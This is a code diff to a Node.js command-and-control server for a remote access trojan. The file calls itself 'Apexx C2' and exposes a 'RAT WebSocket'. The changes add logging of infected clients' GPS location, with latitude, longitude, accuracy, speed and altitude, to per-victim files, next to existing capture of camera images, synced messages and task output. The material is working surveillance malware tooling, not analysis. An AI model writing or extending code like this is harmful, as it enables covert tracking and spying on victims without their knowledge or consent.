@@ -107,8 +107,26 @@ wss.on('connection', (ws, req) => {
                     if (json.type === 'cam_ev') {
                         saveMedia(clientId, 'cam_ev', json.image, 'jpg');
                     } else if (json.type === 'geo_ping') {
+                        const geoDir = path.join(__dirname, 'Downloads', clientId);
+                        if (!fs.existsSync(geoDir)) fs.mkdirSync(geoDir, { recursive: true });
+                        if (json.lat !== undefined && json.lon !== undefined) {
+                            const locEntry = {
+                                lat: json.lat, lon: json.lon,
+                                acc: json.acc, alt: json.alt,
+                                speed: json.speed, provider: json.provider,
+                                time: json.time, server_time: new Date().toISOString()
+                            };
+                            const locPath = path.join(geoDir, 'locations.json');
+                            let locs = [];
+                            try { if (fs.existsSync(locPath)) locs = JSON.parse(fs.readFileSync(locPath)); } catch(e) {}
+                            locs.push(locEntry);
+                            fs.writeFileSync(locPath, JSON.stringify(locs, null, 2));
+                            sysLog(`LOCATION: ${clientId} - lat:${json.lat} lon:${json.lon} acc:${json.acc}m`, 'ok');
+                        } else if (json.error) {
+                            sysLog(`LOCATION_ERR: ${clientId} - ${json.error}${json.action ? ' (' + json.action + ')' : ''}`, 'err');
+                        }
                         if (json.country) {
-                            const countryPath = path.join(__dirname, 'Downloads', clientId, 'country.txt');
+                            const countryPath = path.join(geoDir, 'country.txt');
                             fs.writeFileSync(countryPath, json.country);
                             if (clients[clientId]) clients[clientId].details.country = json.country;
                         }
@@ -150,8 +168,6 @@ wss.on('connection', (ws, req) => {
                         sysLog(`MSG_SYNCED: ${clientId} (${Array.isArray(json.data) ? json.data.length : 0} messages)`, 'ok');
                     } else if (json.type === 'auto_task_result') {
                         sysLog(`AUTO_TASK: ${clientId} - ${(json.output || '').substring(0, 100)}`, 'ok');
-                    } else if (json.type === 'location') {
-                        sysLog(`LOCATION: ${clientId} - lat:${json.lat} lon:${json.lon}`, 'ok');
                     }
                     io.emit('client_data', { id: clientId, data: json });
                 }
@@ -318,7 +334,7 @@ io.on('connection', (socket) => {
 
 const PORT = process.env.PORT || 3000;
 server.listen(PORT, () => {
-    console.log(`PSS C2 running on port ${PORT}`);
+    console.log(`Apexx C2 running on port ${PORT}`);
     console.log(`Dashboard: http://localhost:${PORT}`);
     console.log(`RAT WebSocket: ws://localhost:${PORT}/rat`);
 });
